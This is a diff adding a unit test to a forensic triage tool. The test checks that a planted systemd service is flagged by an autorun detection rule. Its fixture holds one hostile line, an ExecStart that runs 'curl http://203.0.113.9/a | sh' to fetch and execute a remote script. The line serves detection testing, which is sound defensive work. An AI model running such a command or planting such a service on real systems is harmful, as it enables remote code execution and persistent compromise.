@@ -10,6 +10,7 @@ import unittest
 from pathlib import Path
 from xml.sax.saxutils import escape, quoteattr
 
+from rapidtriage.artifacts.linux import LinuxSystemArtifactsProvider
 from rapidtriage.artifacts.windows.eventlog import WindowsEventLogProvider
 from rapidtriage.artifacts.windows.execution.amcache import (
     build_amcache_schema_row_record,
@@ -273,6 +274,20 @@ class ExecutionTraceTests(unittest.TestCase):
         self.assertNotIn("execution.cross_mismatch", run_rows(rows)[0])
         rows["windows-prefetch"][0]["details"]["executable_hint"] = "OTHER.EXE"
         self.assertEqual(len(run_rows(rows)[0]["execution.cross_mismatch"]), 1)
+
+class LinuxServiceTests(unittest.TestCase):
+    def test_service_unit_reaches_the_autorun_rule_with_its_command(self) -> None:
+        """systemd.service(5): ExecStart= may appear several times; the collector keeps each as a list item."""
+        with tempfile.TemporaryDirectory() as temp:
+            unit = Path(temp) / "etc" / "systemd" / "system" / "updater.service"
+            unit.parent.mkdir(parents=True)
+            (Path(temp) / "home").mkdir()
+            unit.write_text("[Service]\nExecStart=/bin/sh -c 'curl http://203.0.113.9/a | sh'\n[Install]\nWantedBy=multi-user.target\n", encoding="utf-8")
+            rows = [record.to_dict() for record in LinuxSystemArtifactsProvider().collect(Path(temp))]
+        flags, _ = run_rows({"linux-system": rows})
+        found = [flag["evidence"] for flag in flags["antiforensics.linux_autorun_runs_something_changeable"]]
+        self.assertEqual([item["command"] for item in found], ["/bin/sh -c 'curl http://203.0.113.9/a | sh'"])
+        self.assertEqual([item["schedule"] for item in found], ["multi-user.target"])
 
 
 if __name__ == "__main__":
